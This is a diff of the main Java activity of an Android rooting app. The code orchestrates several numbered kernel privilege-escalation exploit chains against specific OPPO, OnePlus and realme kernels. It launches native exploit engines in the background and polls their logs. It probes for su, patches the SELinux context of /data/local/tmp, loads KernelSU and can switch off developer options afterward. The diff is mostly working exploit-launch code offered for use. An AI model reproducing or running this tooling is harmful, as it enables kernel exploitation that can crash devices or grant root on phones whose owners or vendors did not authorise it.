+                if (Shz.ready()) {
+                    StringBuilder c = new StringBuilder();
+
+                    c.append("for f in");
+                    for (String f : RUN_LOG_FILES) c.append(' ').append(f);
+                    c.append("; do echo \"@@FILE $f\"; cat \"$f\" 2>/dev/null || echo '(missing)'; done; ");
+                    c.append("echo '@@FILE dmesg'; dmesg 2>&1 | tail -n 400; ");
+                    c.append("echo '@@FILE pstore'; for f in /sys/fs/pstore/*; do [ -f \"$f\" ] || continue; ");
+                    c.append("echo \"---- $f ----\"; head -c 200000 \"$f\" 2>&1 | tr -d '\\000'; echo; done 2>&1; ");
+                    c.append("[ -f /proc/last_kmsg ] && { echo '---- /proc/last_kmsg ----'; ");
+                    c.append("head -c 200000 /proc/last_kmsg 2>&1; }; true");
+                    final String fcmd = c.toString();
+                    final String[] holder = new String[1];
+                    Thread t = new Thread(new Runnable() {
+                        @Override public void run() {
+                            try {
+                                holder[0] = Shz.exec(new String[]{"/system/bin/sh", "-c", fcmd},
+                                        new String[]{"PATH=/system/bin:/system/xbin", "HOME=/"}, "/");
+                            } catch (Throwable ignored) {}
                         }
-                    } catch (Throwable t) {
-                        out = "(error) " + t;
+                    }, "export-dump");
+                    t.setDaemon(true);
+                    t.start();
+                    try { t.join(EXPORT_WAIT_MS); } catch (InterruptedException ignored) {}
+                    String out = holder[0];
+                    if (t.isAlive()) {
+                        append("[log] 读取日志超时 " + (EXPORT_WAIT_MS / 1000) + "s，改用自动快照");
+                    } else if (out != null && !out.contains("__ERR__")) {
+                        live = true;
+                        String[] parts = out.split("@@FILE ", -1);
+                        for (int i = 1; i < parts.length; i++) {
+                            int nl = parts[i].indexOf('\n');
+                            if (nl <= 0) continue;
+                            dump.put(parts[i].substring(0, nl).trim(),
+                                    parts[i].substring(nl + 1));
+                        }
                     }
-                    sb.append(out).append('\n');
                 }
+                for (String f : RUN_LOG_FILES) {
+                    sb.append("===== ").append(f).append(" =====\n");
+                    String body = live ? dump.get(f) : null;
+                    if (body != null) {
+                        sb.append(body);
+                        if (!body.endsWith("\n")) sb.append('\n');
+                        continue;
+                    }
+                    String snap = readRunLogSnapshot(f);
+                    if (snap != null) {
+                        sb.append("(Shizuku 不可用，以下为自动快照)\n").append(snap).append('\n');
+                        continue;
+                    }
+                    sb.append(Shz.ready() ? "(read failed)\n" : "(Shizuku 未运行，且无自动快照)\n");
+                }
+                sb.append("===== kernel dmesg =====\n")
+                        .append(live && dump.containsKey("dmesg")
+                                ? dump.get("dmesg")
+                                : "(Shizuku 未运行，未读取 dmesg)").append('\n');
+                sb.append("===== kernel pstore =====\n")
+                        .append(live && dump.containsKey("pstore")
+                                ? dump.get("pstore")
+                                : "(Shizuku 未运行，未读取 pstore)").append('\n');
                 try {
                     java.io.File wl = new java.io.File(getFilesDir(), "wadb.log");
                     if (wl.exists()) {
@@ -3500,6 +4597,27 @@ public class MainActivity extends Activity {
                         int n = fis.read(all);
                         fis.close();
                         if (n > 0) sb.append(new String(all, 0, n, "UTF-8")).append('\n');
+                    }
+                } catch (Throwable ignored) {}
+                try {
+                    java.io.File uar = new java.io.File(
+                            new java.io.File(getFilesDir(), "uar61821"), "run.log");
+                    if (uar.exists()) {
+                        sb.append("===== app files/uar61821/run.log =====\n");
+                        long flen = uar.length();
+                        long want = Math.min(flen, 3000000L);
+                        java.io.RandomAccessFile raf = new java.io.RandomAccessFile(uar, "r");
+                        raf.seek(flen - want);
+                        byte[] all = new byte[(int) want];
+                        int total = 0;
+                        while (total < all.length) {
+                            int n = raf.read(all, total, all.length - total);
+                            if (n <= 0) break;
+                            total += n;
+                        }
+                        raf.close();
+                        if (flen > want) sb.append("...(前面省略 ").append(flen - want).append(" 字节)\n");
+                        if (total > 0) sb.append(new String(all, 0, total, "UTF-8")).append('\n');
                     }
                 } catch (Throwable ignored) {}
                 sb.append("===== app console =====\n").append(log);
@@ -3559,14 +4677,22 @@ public class MainActivity extends Activity {
 
     private void startRun() {
         if (running) return;
-        if (!Shz.ready()) {
-            setStatus(CHIP_AMBER, "请先授权");
-            append("[-] Shizuku 尚未授权，也未连接无线 ADB。");
-            return;
-        }
         if (match == null || options.isEmpty()) {
             setStatus(CHIP_RED, "内核未匹配");
             append("[-] 当前内核不在支持列表中: " + release);
+            return;
+        }
+        if (selectedOption < 0 || selectedOption >= options.size()) selectedOption = 0;
+        final Option sel = options.get(selectedOption);
+        if ("cve98432".equals(sel.kind)) {
+            startCve98432Test();
+            return;
+        }
+        /* 143204 直接在应用内执行，不看 Shizuku / 无线 ADB 状态。 */
+        final boolean noShell = "uar61821".equals(sel.kind) || "uar".equals(sel.kind);
+        if (!noShell && !Shz.ready()) {
+            setStatus(CHIP_AMBER, "请先授权");
+            append("[-] " + Shz.channelName() + " 尚未授权，也未连接无线 ADB。");
             return;
         }
         String bootId = readBootId();
@@ -3585,19 +4711,214 @@ public class MainActivity extends Activity {
             return;
         }
         final String bid = bootId;
-        String msg = "即将使用 " + opt.title + "（" + opt.desc + "）。\n\n"
-                + "请确认：刚重启不久、本开机未执行过其他内核漏洞、已安装 KernelSU 管理器并通过 Shizuku 授权。\n\n"
+        String msg = ("uar61821".equals(opt.kind)
+                   ? "此漏洞直接在应用内执行，不需要 Shizuku / 无线 ADB 授权。\n请确认：刚重启不久、本开机未执行过其他内核漏洞、已安装 KernelSU 管理器。\n\n"
+                   : ("uar".equals(opt.kind) && !Shz.ready()
+                      ? "6.12 的 143204 链需部署到 /data/local/tmp，仍需 Shizuku / 无线 ADB 授权；当前未授权，继续会直接中止。\n\n"
+                      : "请确认：刚重启不久、本开机未执行过其他内核漏洞、已安装 KernelSU 管理器并通过 Shizuku 授权。\n\n"))
                 + "失败可能导致黄屏、重启或内核 panic。若某个漏洞曾黄屏/重启，重启后请改选另一个可用漏洞。";
-        new AlertDialog.Builder(this)
-                .setTitle("开始前确认")
-                .setMessage(msg)
-                .setNegativeButton("取消", null)
-                .setPositiveButton("继续提权", new android.content.DialogInterface.OnClickListener() {
-                    @Override public void onClick(android.content.DialogInterface d, int w) {
-                        beginRun(opt, bid);
-                    }
-                })
-                .show();
+        final String bodyText = msg;
+        showConfirmDialog(opt, bid, bodyText);
+    }
+
+    @Override
+    protected void onActivityResult(int requestCode, int resultCode, Intent data) {
+        super.onActivityResult(requestCode, resultCode, data);
+        if (requestCode == REQ_VPN) {
+            if (resultCode == RESULT_OK) {
+                startVpnTestService();
+            } else {
+                append("[-] 未授权 VPN，98432 测试未启动");
+                finishCve98432Test(false);
+            }
+        }
+    }
+
+    private void startCve98432Test() {
+        if (running) return;
+        Intent prep = VpnService.prepare(this);
+        running = true;
+        runBtn.setEnabled(false);
+        checkBtn.setEnabled(false);
+        permBtn.setEnabled(false);
+        runBtn.setAlpha(0.55f);
+        busy.setVisibility(View.VISIBLE);
+        setStatus(CHIP_AMBER, "98432 测试中…");
+        append("[*] 启动 CVE-2026-98432 4.19 TCP UAF 测试（不 root）");
+        if (prep != null) {
+            try {
+                startActivityForResult(prep, REQ_VPN);
+            } catch (Throwable t) {
+                append("[-] VPN 授权界面启动失败: " + t);
+                finishCve98432Test(false);
+            }
+        } else {
+            startVpnTestService();
+        }
+    }
+
+    private void startVpnTestService() {
+        final File logFile = new File(getFilesDir(), "cve98432.log");
+        try {
+            Intent svc = new Intent(this, Cve98432VpnService.class);
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(svc); else startService(svc);
+        } catch (Throwable t) {
+            append("[-] 98432 测试服务启动失败: " + t);
+            finishCve98432Test(false);
+            return;
+        }
+        new Thread(new Runnable() {
+            @Override public void run() {
+                long pos = 0;
+                boolean sawRunning = false;
+                long start = System.currentTimeMillis();
+                while (System.currentTimeMillis() - start <
+                        (Cve98432VpnService.runSeconds() + 25) * 1000L) {
+                    boolean alive = Cve98432VpnService.isRunning();
+                    if (alive) sawRunning = true;
+                    try {
+                        if (logFile.exists()) {
+                            RandomAccessFile raf = new RandomAccessFile(logFile, "r");
+                            long len = raf.length();
+                            if (len > pos) {
+                                raf.seek(pos);
+                                byte[] buf = new byte[(int) Math.min(4096, len - pos)];
+                                int n = raf.read(buf);
+                                if (n > 0) {
+                                    pos += n;
+                                    append(new String(buf, 0, n, "UTF-8").trim());
+                                }
+                            }
+                            raf.close();
+                        }
+                    } catch (Throwable ignored) {}
+                    if (sawRunning && !alive) break;
+                    if (!sawRunning && System.currentTimeMillis() - start > 8000L) break;
+                    try { Thread.sleep(1000L); } catch (InterruptedException ignored) {}
+                }
+                if (Cve98432VpnService.isRunning()) {
+                    try { stopService(new Intent(MainActivity.this, Cve98432VpnService.class)); } catch (Throwable ignored) {}
+                }
+                append("[*] 98432 测试结束: " + Cve98432VpnService.statusText());
+                finishCve98432Test(Cve98432VpnService.hitCount() > 0);
+            }
+        }, "cve98432-tail").start();
+    }
+
+    private void finishCve98432Test(final boolean hit) {
+        ui.post(new Runnable() {
+            @Override public void run() {
+                running = false;
+                runBtn.setEnabled(true);
+                checkBtn.setEnabled(true);
+                permBtn.setEnabled(true);
+                runBtn.setAlpha(1f);
+                busy.setVisibility(View.GONE);
+                setStatus(hit ? CHIP_GREEN : CHIP_AMBER,
+                        hit ? "98432 UAF 命中" : "98432 测试结束");
+            }
+        });
+    }
+
+    /** 与应用同风格的「开始前确认」卡片（替代系统灰底 AlertDialog）。 */
+    private void showConfirmDialog(final Option opt, final String bid, String msg) {
+        LinearLayout box = new LinearLayout(this);
+        box.setOrientation(LinearLayout.VERTICAL);
+        box.setPadding(dp(22), dp(20), dp(22), dp(16));
+        box.setBackground(roundedStroke(CARD, 22, CARD_STROKE));
+
+        TextView title = label("开始前确认", 19f, TEXT);
+        title.setTypeface(null, android.graphics.Typeface.BOLD);
+        box.addView(title);
+
+        TextView ver = label(opt.title, 11.5f, ACCENT);
+        ver.setTypeface(null, android.graphics.Typeface.BOLD);
+        ver.setPadding(dp(10), dp(4), dp(10), dp(4));
+        ver.setBackground(rounded(0xFF173B34, 20));
+        LinearLayout.LayoutParams vlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.WRAP_CONTENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        vlp.topMargin = dp(10);
+        box.addView(ver, vlp);
+
+        TextView descView = label(opt.desc, 11f, MUTED);
+        LinearLayout.LayoutParams dslp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        dslp.topMargin = dp(6);
+        box.addView(descView, dslp);
+
+        TextView body = new TextView(this);
+        body.setText(msg);
+        body.setTextSize(13.5f);
+        body.setTextColor(0xFFD6E6F5);
+        body.setLineSpacing(dp(4), 1.05f);
+        LinearLayout.LayoutParams blp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        blp.topMargin = dp(12);
+        box.addView(body, blp);
+
+        View div = new View(this);
+        div.setBackgroundColor(0xFF1E3A52);
+        LinearLayout.LayoutParams dlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, dp(1));
+        dlp.topMargin = dp(16);
+        dlp.bottomMargin = dp(14);
+        box.addView(div, dlp);
+
+        LinearLayout row = new LinearLayout(this);
+        row.setOrientation(LinearLayout.HORIZONTAL);
+        TextView cancel = dialogButton("取消", MUTED, 0xFF163047, false);
+        LinearLayout.LayoutParams clp = new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
+        clp.rightMargin = dp(10);
+        row.addView(cancel, clp);
+        TextView go = dialogButton("继续提权", 0xFF04201C, ACCENT, true);
+        row.addView(go, new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 1.4f));
+        box.addView(row);
+
+        final AlertDialog dlg = new AlertDialog.Builder(this).setView(box).create();
+        cancel.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { dlg.dismiss(); }
+        });
+        go.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                dlg.dismiss();
+                beginRun(opt, bid);
+            }
+        });
+        dlg.show();
+        try {
+            Window w = dlg.getWindow();
+            if (w != null) {
+                w.setBackgroundDrawable(new android.graphics.drawable.ColorDrawable(
+                        android.graphics.Color.TRANSPARENT));
+                WindowManager.LayoutParams lp = new WindowManager.LayoutParams();
+                lp.copyFrom(w.getAttributes());
+                lp.width = (int) (getResources().getDisplayMetrics().widthPixels * 0.92f);
+                lp.height = WindowManager.LayoutParams.WRAP_CONTENT;
+                w.setAttributes(lp);
+            }
+        } catch (Throwable ignored) {}
+    }
+
+    /** /data/local/tmp 可写性 + SELinux 上下文预检（无线 ADB / Shizuku 的 shell 身份）。 */
+    private String preflightTmp(String[] baseEnv) {
+        String cmd = "echo '[pf] id: '$(id 2>&1); "
+                + "echo '[pf] tmp: '$(ls -ldZ /data/local/tmp 2>&1); "
+                + "if touch /data/local/tmp/.oplusroot_pf_$$ 2>&1; then "
+                + "echo '[pf] touch=ok'; rm -f /data/local/tmp/.oplusroot_pf_$$; "
+                + "else echo '[pf] touch=fail'; "
+                + "for c in \"chcon u:object_r:shell_data_file:s0 /data/local/tmp\" "
+                + "\"toybox chcon u:object_r:shell_data_file:s0 /data/local/tmp\" "
+                + "\"restorecon /data/local/tmp\" "
+                + "\"setfattr -n security.selinux -v u:object_r:shell_data_file:s0 /data/local/tmp\"; do "
+                + "echo \"[pf] try: $c\"; $c 2>&1; done; "
+                + "if touch /data/local/tmp/.oplusroot_pf_$$ 2>&1; then "
+                + "echo '[pf] fix=ok'; rm -f /data/local/tmp/.oplusroot_pf_$$; "
+                + "else echo '[pf] fix=fail（需 root: restorecon /data/local/tmp）'; fi; fi";
+        String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
+        if (out == null) out = "";
+        return out.replace("__EXIT__0", "").trim();
     }
 
     private void beginRun(final Option opt, final String bootId) {
@@ -3616,13 +4937,25 @@ public class MainActivity extends Activity {
                 try {
                     String nativeDir = getApplicationInfo().nativeLibraryDir;
                     String filesDir = getFilesDir().getAbsolutePath();
+                    final boolean allowShellOn = prefs.getBoolean("allow_shell", true);
                     String[] baseEnv = {
                             "PATH=/system/bin:/system/xbin:/data/adb/ksu/bin",
-                            "HOME=/"
+                            "HOME=/",
+                            "ALLOW_SHELL=" + (allowShellOn ? "--allow-shell" : "")
                     };
-                    String pm = Shz.exec(new String[]{"/system/bin/sh", "-c",
-                            "pm path " + managerPkg}, baseEnv, "/");
-                    if (!pm.contains("package:")) {
+                    append("[*] allow_shell: "
+                            + (allowShellOn ? "开（提权后 shell 自动获得 root）" : "关"));
+                    boolean installed = false;
+                    try {
+                        getPackageManager().getPackageInfo(managerPkg, 0);
+                        installed = true;
+                    } catch (Throwable ignored) {}
+                    if (!installed && Shz.ready()) {
+                        String pm = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                                "pm path " + managerPkg}, baseEnv, "/");
+                        installed = pm.contains("package:");
+                    }
+                    if (!installed) {
                         append("[-] 未安装所选管理器: " + managerLabel + " (" + managerPkg + ")");
                         return;
                     }
@@ -3634,6 +4967,15 @@ public class MainActivity extends Activity {
                             .apply();
                     marked = true;
 
+                    if (Shz.ready()) {
+                        try { append(preflightTmp(baseEnv)); } catch (Throwable ignored) {}
+                    }
+
+                    final boolean appCtx = "uar61821".equals(opt.kind);
+                    if ("uar".equals(opt.kind) && !Shz.ready()) {
+                        append("[!] 6.12 的 143204 链需部署到 /data/local/tmp，仍需 Shizuku / 无线 ADB 授权。");
+                        return;
+                    }
                     String chainOut = "";
                     if ("uhidroot".equals(opt.kind)) {
                         append("[*] 漏洞: " + opt.title + " · " + opt.desc);
@@ -3647,11 +4989,23 @@ public class MainActivity extends Activity {
                         append("[*] 开始执行 Timer 引擎，最长等待 360 秒…");
                         chainOut = runTimer(baseEnv);
                         append(chainOut);
+                    } else if ("cve99235".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 99491 slide + 99235 实验链，最长等待 660 秒…");
+                        chainOut = runCve99235(baseEnv, opt);
+                        append(chainOut);
+                    } else if ("cve99235_515".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 5.15 99235 实验链，最长等待 240 秒…");
+                        chainOut = runCve99235_515(baseEnv, opt);
+                        append(chainOut);
                     } else if ("ghostlock".equals(opt.kind)) {
                         append("[*] 漏洞: " + opt.title + " · " + opt.desc);
                         append("[*] 内核: " + release);
-                        append("[*] 开始执行 GhostLock 4.9 引擎，最长等待 360 秒…");
-                        chainOut = runGhostlock(baseEnv);
+                        append("[*] 开始执行 " + opt.title + " 引擎，最长等待 360 秒…");
+                        chainOut = runGhostlock(baseEnv, opt);
                         append(chainOut);
                     } else if ("uar".equals(opt.kind)) {
                         append("[*] 漏洞: " + opt.title + " · " + opt.desc);
@@ -3662,13 +5016,14 @@ public class MainActivity extends Activity {
                     } else if ("uar61821".equals(opt.kind)) {
                         append("[*] 漏洞: " + opt.title + " · " + opt.desc);
                         append("[*] 内核: " + release);
-                        append("[*] 开始执行 CVE-2026-143204 (6.18 UMH) 实验链，最长等待 360 秒…");
+                        append("[*] 开始执行 CVE-2026-143204 (6.18 UMH) 实验链，最长等待 840 秒…");
                         chainOut = runUar61821(baseEnv, opt.arg);
                         append(chainOut);
                     } else {
                         List<String> env = new ArrayList<String>();
                         env.add("PATH=/system/bin:/system/xbin:/data/adb/ksu/bin");
                         env.add("HOME=/");
+                        env.add("ALLOW_SHELL=" + (allowShellOn ? "--allow-shell" : ""));
                         env.add("PYB110_DIR=" + nativeDir);
                         env.add("PYB110_MANAGER=" + managerName);
                         env.add("PYB110_MANAGER_PKG=" + managerPkg);
@@ -3688,25 +5043,34 @@ public class MainActivity extends Activity {
                         if ("yes".equals(opt.payload)) {
                             env.add("PAYLOAD_CMD=sh /data/local/tmp/ksu_stage.sh " + managerPkg);
                         }
-                        boolean gf957 = release.contains("gf957accaf563")
-                                && opt.id.equals("cve99491-61821");
+                        boolean c61821 = opt.id.equals("cve99491-61821");
                         if (opt.id.equals("cve99491-a6x-102")
                                 || opt.id.equals("cve99491-pls120-100")
                                 || opt.id.equals("cve99491-realme-v70")
-                                || gf957) {
+                                || c61821) {
                             try {
                                 boolean isA6x = opt.id.equals("cve99491-a6x-102");
-                                String asset = isA6x
-                                        ? "profile_a6x_g2e4dc_99491.json"
-                                        : (opt.id.equals("cve99491-realme-v70")
-                                           ? "profile_realme_v70_gc3fe2bc1b709.json"
-                                           : (gf957
-                                              ? "profile_pyb110_gf957_cve99491.json"
-                                              : "profile_pls120_g22682f37bda8.json"));
-                                String tag = isA6x ? "A6x"
-                                        : (opt.id.equals("cve99491-realme-v70")
-                                           ? "realme V70"
-                                           : (gf957 ? "OnePlus 16 gf957" : "OPPO A6 5G (PLS120)"));
+                                String asset;
+                                String tag;
+                                if (isA6x) {
+                                    asset = "profile_a6x_g2e4dc_99491.json";
+                                    tag = "A6x";
+                                } else if (opt.id.equals("cve99491-realme-v70")) {
+                                    asset = "profile_realme_v70_gc3fe2bc1b709.json";
+                                    tag = "realme V70";
+                                } else if (opt.id.equals("cve99491-pls120-100")) {
+                                    asset = "profile_pls120_g22682f37bda8.json";
+                                    tag = "OPPO A6 5G (PLS120)";
+                                } else if (release.contains("g7fcbffcad3e1")) {
+                                    asset = "profile_pyb110_g7fcbff_99491.json";
+                                    tag = "OnePlus 16 PYB110";
+                                } else if (release.contains("g5489049")) {
+                                    asset = "profile_pyb110_g5489049_99491.json";
+                                    tag = "OnePlus 16 / Find X10 Pro Max";
+                                } else {
+                                    asset = "profile_pyb110_gf957_cve99491.json";
+                                    tag = "OnePlus 16 gf957";
+                                }
                                 File prof = new File(getExternalFilesDir(null), asset);
                                 copyAsset(asset, prof);
                                 Shz.exec(new String[]{"/system/bin/sh", "-c",
@@ -3731,25 +5095,86 @@ public class MainActivity extends Activity {
                         append("[*] 引擎: " + opt.lib + " " + opt.arg);
                         append("[*] 开始执行，请保持 App 在前台…");
                         {
+                            /* 用 libptytee.so 给引擎一个 pty（stdio 行缓冲，每行
+                             * 立刻落盘到 shark_last.log），但**后台启动**、用
+                             * setsid 脱离当前 ADB shell —— 无线调试的连接会在中途
+                             * 被系统断掉（日志里 120s 处 EOFException），引擎若攥
+                             * 在这条长连接里就跟着一起死。启动后 App 用短连接
+                             * 轮询日志，连接断了重连后还能接着读。 */
+                            String logPath = "/data/local/tmp/shark_last.log";
                             StringBuilder sh = new StringBuilder();
+                            sh.append("rm -f ").append(logPath).append("; cd ")
+                              .append('\'').append(nativeDir).append('\'')
+                              .append(" && setsid '").append(nativeDir)
+                              .append("/libptytee.so' '").append(logPath).append('\'');
                             for (String c : cmd) {
-                                if (sh.length() > 0) sh.append(' ');
-                                sh.append('\'').append(c.replace("'", "'\\''")).append('\'');
+                                sh.append(' ').append('\'')
+                                  .append(c.replace("'", "'\\''")).append('\'');
                             }
-                            sh.append(" 2>&1 | tee /data/local/tmp/shark_last.log");
-                            chainOut = Shz.exec(new String[]{"/system/bin/sh", "-c", sh.toString()},
-                                    env.toArray(new String[0]), nativeDir);
-                            append(chainOut);
+                            sh.append(" </dev/null >/dev/null 2>&1 & sleep 1; echo SHARK_STARTED");
+                            final String[] penv = env.toArray(new String[0]);
+                            String launchOut = Shz.exec(new String[]{"/system/bin/sh", "-c", sh.toString()},
+                                    penv, nativeDir);
+                            append("[*] 引擎已后台启动: " + launchOut.replace("__EXIT__0", "").trim());
+
+                            StringBuilder cbuf = new StringBuilder();
+                            int waited = 0;
+                            boolean finished = false;
+                            for (int i = 0; i < 240 && !finished; i++) {
+                                Thread.sleep(2000);
+                                waited += 2;
+                                String all = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                                        "cat " + logPath + " 2>/dev/null"}, penv, "/");
+                                if (all != null && !all.contains("__ERR__")) {
+                                    int cut = all.lastIndexOf("__EXIT__");
+                                    if (cut >= 0) all = all.substring(0, cut);
+                                    String prev = cbuf.toString();
+                                    if (all.startsWith(prev)) {
+                                        String delta = all.substring(prev.length());
+                                        if (delta.length() > 0) { cbuf.append(delta); append(delta); }
+                                    } else if (all.length() > 0) {
+                                        cbuf = new StringBuilder(all);
+                                        append(all);
+                                    }
+                                    String full = cbuf.toString();
+                                    /* "DONE" 必须整行匹配：cph2841 的日志中间
+                                     * 有 PLANT_AGENT_DONE，用 contains("DONE")
+                                     * 会在模块刚加载完就提前收工，su 还没就绪就
+                                     * 去检测（2.28 是等引擎整个跑完的）。 */
+                                    boolean sawDone = false;
+                                    for (String line : full.replace("\r", "").split("\n")) {
+                                        if (line.trim().equals("DONE")) { sawDone = true; break; }
+                                    }
+                                    finished = sawDone
+                                            || full.contains("PLANT_FAIL")
+                                            || full.contains("LATE_LOAD_FAIL")
+                                            || full.contains("TEMPROOT_TIMEOUT")
+                                            || full.contains("fake chain complete")
+                                            || full.contains("SU_WAIT_TIMEOUT");
+                                }
+                                if (i > 0 && i % 15 == 0 && !finished) {
+                                    append("[*] 引擎仍在执行，已等待 " + waited + " 秒…");
+                                }
+                            }
+                            chainOut = cbuf.toString();
+                            if (!finished) append("[!] 引擎在 480 秒内没有结束标记。");
                         }
                     }
 
+                    if (chainOut.contains("already ran a fire run")) {
+                        append("[!] 引擎拒绝了本次触发：本开机已经执行过一次（armed 状态不会复位），必须重启手机再试。");
+                        append("    （不是链路失败，重启后重新点即可；同一开机重复触发还可能 panic。）");
+                    }
                     String suCmd = "for su in /system/bin/su /debug_ramdisk/su "
                             + "/data/adb/ksu/bin/su /data/adb/ksud; do "
                             + "if [ -x \"$su\" ]; then echo \"using $su\"; "
                             + "\"$su\" -c id 2>&1 || \"$su\" -c id; exit 0; fi; done; "
+                            + "o=$(/system/bin/su -c id 2>&1); "
+                            + "case \"$o\" in *uid=0*) "
+                            + "echo \"using /system/bin/su (sucompat)\"; "
+                            + "echo \"$o\"; exit 0;; esac; "
+                            + "echo \"sucompat probe: $(echo \"$o\" | head -n 1)\"; "
                             + "echo NO_SU_BINARY; command -v su || true";
-                    String id = Shz.exec(new String[]{"/system/bin/sh", "-c", suCmd},
-                            baseEnv, "/");
                     /*
                      * The module can be live while userspace su is still
                      * missing (late-load does not install it).  The late-load
@@ -3761,7 +5186,29 @@ public class MainActivity extends Activity {
                             || chainOut.contains("loaded rc=0")
                             || chainOut.contains("[+] ksu ready")
                             || chainOut.contains("modules=1")
-                            || chainOut.contains("ladder ok=1");
+                            || chainOut.contains("ladder ok=1")
+                            || chainOut.contains("UMH_RESULT_LIVE=1")
+                            || chainOut.contains("RESULT=KSU_LIVE")
+                            || chainOut.contains("module Live after")
+                            || chainOut.contains("[ksu] module live")
+                            || chainOut.contains("MODULE_LOADED")
+                            || chainOut.contains("kernelsu_live=true")
+                            || chainOut.contains("@@EV verify done")
+                            || chainOut.contains("ksu: done uid=");
+                    String id;
+                    if (!allowShellOn) {
+                        /* 关闭 allow_shell 后 shell(uid 2000) 不再自动获得 root，
+                         * 不能用 su 检测判定成功；以模块 live 标记为准。 */
+                        id = moduleLive ? "uid=0(root) module-only" : "NO_SU_BINARY";
+                        if (moduleLive)
+                            append("[*] 已关闭 allow_shell，跳过 shell su 检测。");
+                    } else if (appCtx && !Shz.ready()) {
+                        /* 应用内直接跑，没有 shell 可用：按引擎/助手输出判定。 */
+                        id = moduleLive ? "uid=0(root) app-context" : "NO_SU_BINARY";
+                    } else {
+                        id = Shz.exec(new String[]{"/system/bin/sh", "-c", suCmd},
+                                baseEnv, "/");
+                    }
                     boolean managerOpened = false;
                     if (!id.contains("uid=0") && moduleLive) {
                         append("[*] 模块已加载，正在拉起管理器以生成 su…");
@@ -3788,7 +5235,7 @@ public class MainActivity extends Activity {
                                     append("[!] 无法找到管理器启动入口");
                             }
                         }
-                        for (int i = 0; i < 30 && !id.contains("uid=0"); i++) {
+                        for (int i = 0; i < 30 && !id.contains("uid=0") && Shz.ready(); i++) {
                             Thread.sleep(2000);
                             id = Shz.exec(new String[]{"/system/bin/sh", "-c", suCmd},
                                     baseEnv, "/");
@@ -3799,6 +5246,8 @@ public class MainActivity extends Activity {
                     }
                     append("[*] su 检测:\n" + id);
                     ok = id.contains("uid=0");
+                    if (ok)
+                        disableDeveloperOptionsIfEnabled(baseEnv);
                     if (ok && !managerOpened) {
                         append("[*] 提权成功，正在打开管理器…");
                         try {
@@ -3822,7 +5271,9 @@ public class MainActivity extends Activity {
                     if (marked) {
                         prefs.edit().putString("last_result", ok ? "success" : "fail").apply();
                     }
+                    snapshotRunLogs();
                     final boolean success = ok;
+                    final boolean shzOk = Shz.ready();
                     ui.post(new Runnable() {
                         @Override public void run() {
                             running = false;
@@ -3833,8 +5284,9 @@ public class MainActivity extends Activity {
                             runBtn.setAlpha(1f);
                             if (success) {
                                 setStatus(CHIP_GREEN, "提权成功");
-                                setChip(shizukuChip, "Shizuku 已授权", CHIP_GREEN);
-                                setChip(managerChip, "KernelSU 已安装", CHIP_GREEN);
+                                if (shzOk)
+                                    setChip(shizukuChip, Shz.channelName() + " 已授权", CHIP_GREEN);
+                                setChip(managerChip, managerLabel + " 已安装", CHIP_GREEN);
                                 Toast.makeText(MainActivity.this,
                                         "ROOT 成功，仅当前开机有效", Toast.LENGTH_LONG).show();
                                 append("[+] ROOT 成功。重启后需要重新执行。");
@@ -3847,6 +5299,27 @@ public class MainActivity extends Activity {
                 }
             }
         }).start();
+    }
+
+    /** 提权成功后，按选项关闭系统“开发者选项”。 */
+    private void disableDeveloperOptionsIfEnabled(String[] baseEnv) {
+        if (!prefs.getBoolean("auto_disable_devopts", false))
+            return;
+        append("[*] 自动关闭开发者选项…");
+        String cmd = "settings put global development_settings_enabled 0"
+                + " >/dev/null 2>&1; echo DEVOPTS_RC=$?; "
+                + "echo -n 'devopts='; settings get global development_settings_enabled";
+        String out;
+        try {
+            out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
+        } catch (Throwable t) {
+            out = "__ERR__" + t;
+        }
+        append(out);
+        if (out.contains("devopts=0"))
+            append("[+] 开发者选项已关闭");
+        else
+            append("[!] 关闭开发者选项失败（可稍后在系统设置里手动关闭）");
     }
 
     /** Decorative app badge drawn without resources. */
